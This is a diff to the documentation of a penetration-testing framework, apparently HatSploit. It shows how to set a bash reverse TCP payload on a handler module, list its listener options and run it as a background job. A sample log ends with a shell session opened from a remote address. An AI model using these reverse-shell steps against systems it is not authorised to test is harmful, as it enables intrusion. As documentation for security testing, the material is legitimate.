@@ -20,18 +20,21 @@ For using payload with a module, you should not use the `use` command or somethi
 **NOTE:** You can set the payload by its number from `search` or `show` lists.
 
 ```
-(hsf)> use exploit/unix/handler/reverse_tcp
-[*] Using default payload unix/generic/bash_reverse_tcp...
+(hsf)> use exploit/generic/handler/reverse_tcp
+(hsf: exploit: Reverse TCP Handler)> set payload unix/generic/bash_reverse_tcp
+[i] PAYLOAD ==> unix/generic/bash_reverse_tcp
 (hsf: exploit: Reverse TCP Handler)> show options
-
-Module Options (exploit/unix/handler/reverse_tcp):
-
-    Option     Value                            Required    Description                 
-    ------     -----                            --------    -----------                 
-    FOREVER    no                               no          Start listener forever.     
-    LHOST      0.0.0.0                          yes         Local host to listen on.    
-    LPORT      8888                             yes         Local port to listen on.    
-    PAYLOAD    unix/generic/bash_reverse_tcp    yes         Payload to use.             
+ 
+Module Options (exploit/generic/handler/reverse_tcp):
+ 
+    Option     Value                            Required    Description                           
+    ------     -----                            --------    -----------                           
+    BLINDER    no                               yes         Use Blinder.                          
+    LHOST      0.0.0.0                          yes         Local host to listen on.              
+    LPORT      8888                             yes         Local port to listen on.              
+    PAYLOAD    unix/generic/bash_reverse_tcp    yes         Payload to use.                       
+    SRVHOST    0.0.0.0                          yes         Local host to start TCP server on.    
+    SRVPORT    8888                             yes         Local port to start TCP server on.    
  
  
 Payload Options (unix/generic/bash_reverse_tcp):
@@ -61,15 +64,13 @@ Let's run this module and wait for reverse shell connections after the connectio
 
 ```
 (hsf: exploit: Reverse TCP Handler)> run -j
-[*] Running module as a background job...
-[i] Module started as a background job 0.
 
 [*] Starting TCP listener on port 8888...
 [*] Establishing connection (127.0.0.1:49506 -> 0.0.0.0:8888)...
 [*] Sending command payload stage...  
 [*] Starting TCP listener on port 8888...
 [*] Establishing connection (192.168.1.95:49507 -> 0.0.0.0:8888)...
-[+] Shell session 0 opened at 2021-12-18 15:05:23 MSK!
+[+] Shell session 0 opened at 2021-12-18 15:05:23 CET!
 [+] Exploit module completed!         
 (hsf: exploit: Reverse TCP Handler)>
 ```
